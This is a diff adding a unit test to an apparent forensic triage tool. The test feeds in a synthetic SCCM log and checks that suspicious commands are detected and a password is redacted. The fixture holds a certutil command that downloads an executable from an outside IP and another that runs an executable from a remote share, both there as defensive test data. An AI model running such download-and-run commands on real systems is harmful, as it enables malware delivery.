@@ -317,6 +317,21 @@ class Windows(_ti.Investigate):
         tl = [e for e in rep["timeline"] if e["kind"] == "win.teamviewer_incoming"]
         self.assertEqual([e["when_utc"][:19] for e in tl], ["2024-03-01T10:15:00"])
 
+    def test_sccm_log(self):
+        def rec(msg, comp="AppEnforce"):
+            return f'<![LOG[{msg}]LOG]!><time="10:00:00.123+300" date="3-3-2026" component="{comp}" context="" type="1" thread="42" file="x.cpp:1">\r\n'
+        d = (rec('+++ Starting Install enforcement for App DT "Updater 7" ApplicationDeliveryType - ScopeId_X/DeploymentType_Y')
+             + rec('    Prepared command line: cmd.exe /c certutil -urlcache -f http://203.0.113.5/a.exe a.exe --password=SeCrEtSccm')
+             + rec('    Executing Command line: "\\\\10.9.9.9\\share\\update.exe" with system context')).encode()
+        ts, rep = self._go(d)
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "windows_sccm_log")
+        self.assertEqual(ts["e0.windows"]["state"], "completed")
+        f = [x for x in rep["findings"] if x["rule"]]
+        self.assertEqual(sorted((x["rule"], x["basis"][0]["locator"]) for x in f), [("sccm_command_from_share", "line 3"), ("sccm_suspicious_command", "line 2")])
+        self.assertTrue(all(x["explanation"]["catalogued"] for x in f))
+        self.assertEqual(rep["timeline"], [])
+        self.assertNotIn("SeCrEtSccm", repr(rep))
+
     def test_srum(self):
         rclone = "\\Device\\HarddiskVolume3\\Users\\bob\\Downloads\\rclone.exe"
         svchost = "\\Device\\HarddiskVolume3\\Windows\\System32\\svchost.exe"
